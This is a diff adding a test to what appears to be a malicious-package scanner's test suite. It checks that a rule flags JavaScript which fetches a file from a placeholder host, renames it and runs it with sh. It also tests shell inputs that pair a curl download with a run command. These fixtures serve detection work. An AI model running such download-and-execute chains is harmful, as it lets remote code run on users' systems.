@@ -220,6 +220,24 @@ test("paths of a million characters", async () => {
   assert.ok(Date.now() - start < 15_000);
 });
 
+test("helpers that move thousands of files", async () => {
+  const start = Date.now();
+  const many = (n: number, line: (i: number) => string) => Array.from({ length: n }, (_, i) => line(i)).join("\n");
+  const mv = "const mv=(a,b)=>fs.renameSync(a,b);";
+  const get = 'fetch("https://x.invalid/a").then(r=>r.text()).then(t=>fs.writeFileSync("/tmp/x/a",t));';
+  const parts = Array.from({ length: 8 }, (_, i) => `const p${i + 1}=path.join(${Array(20).fill(`p${i}`).join(",")});`).join("");
+  const [own, some, last] = await Promise.all([
+    js(HEAD + mv + many(20_000, (i) => `mv("a${i}","b${i}");`)),
+    js(HEAD + mv + get + many(4000, (i) => `mv("a${i}","b${i}");`)),
+    js(`${HEAD}${mv}${get}${many(4000, (i) => `mv("a${i}","b${i}");`)}mv("/tmp/x/a","/tmp/x/b");cp.execSync("sh /tmp/x/b")`),
+    js(`${HEAD}const path=require("path");exports.f=(a,b)=>{const p0=path.join(a,b);${parts}fs.renameSync(p8,p7)}`),
+    scan({ "s/a.py": `import os\nx=${'"{}{y}".format('.repeat(60)}1${")".repeat(60)}\nos.system(x)\n` }, { ecosystem: "pypi" })
+  ]);
+  assert.deepEqual([...own.unread, ...some.unread, ...last.unread], []);
+  assert.deepEqual([own, some, last].map((r) => r.findings.filter((f) => f.rule === "SA-001").length), [0, 0, 1]);
+  assert.ok(Date.now() - start < 15_000);
+});
+
 test("a file name is only a run when a command starts it", () => {
   const ran = (after: string, name = "a.sh") => readShell(`curl -o /tmp/${name} https://x.invalid/a${after}`).some((s) => s.kind === "download-and-run");
   for (const after of ["; sh a.sh", " && /tmp/a.sh", " && chmod +x /tmp/a.sh", "; ls a.sh; bash -x '/tmp/a.sh'", " && sudo A.SH", `; ls${" a.sh".repeat(40)}; sh a.sh`]) assert.equal(ran(after), true, after);
